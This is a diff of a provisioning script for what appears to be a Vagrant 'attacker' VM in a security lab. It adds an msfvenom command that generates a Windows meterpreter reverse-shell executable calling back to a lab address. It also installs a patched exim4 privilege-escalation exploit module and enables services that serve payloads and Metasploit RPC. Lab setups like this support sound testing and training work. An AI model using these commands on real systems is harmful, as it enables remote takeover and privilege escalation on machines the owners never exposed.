@@ -3,20 +3,15 @@
 echo "Bootstrapping attacker"
 sudo systemctl stop NetworkManager.service
 
-su vagrant -c 'msfrpcd -P msfpassword'
+PAYLOAD_DIR=/opt/payloads
+mkdir -p "$PAYLOAD_DIR"
 
-sudo apt update
-sudo apt install -y lynx # lynx is a useful tool for debugging http servers
-echo "accept_all_cookies=on" >> /home/vagrant/.lynxrc
+msfvenom --payload windows/x64/meterpreter_reverse_tcp LHOST=192.168.0.100 LPORT=4444 --format exe --out "$PAYLOAD_DIR/windows_x64_reverse_meterpreter_4444.exe" --platform windows --arch x64
 
-#sudo apt remove -y libwacom2
-#sudo apt install -y libwacom9
-#sudo apt upgrade -y metasploit-framework
+cp /vagrant/patches/exim4_deliver_message_priv_esc.rb /usr/share/metasploit-framework/modules/exploits/linux/local/exim4_deliver_message_priv_esc.rb # TODO: Remove once upstream has the fix
+cp /vagrant/systemd/msfrpcd.service /etc/systemd/system/
+cp /vagrant/systemd/payload-http.service /etc/systemd/system/
+cp /vagrant/systemd/routes.service /etc/systemd/system/
 
-# partial search in console...
-echo 'autoload -U up-line-or-beginning-search' >> ~/.zshrc
-echo 'autoload -U down-line-or-beginning-search' >> ~/.zshrc
-echo 'zle -N up-line-or-beginning-search' >> ~/.zshrc
-echo 'zle -N down-line-or-beginning-search' >> ~/.zshrc
-echo 'bindkey "$key[Up]" up-line-or-beginning-search' >> ~/.zshrc
-echo 'bindkey "$key[Down]" down-line-or-beginning-search' >> ~/.zshrc
+systemctl daemon-reload
+systemctl enable --now msfrpcd.service payload-http.service routes.service
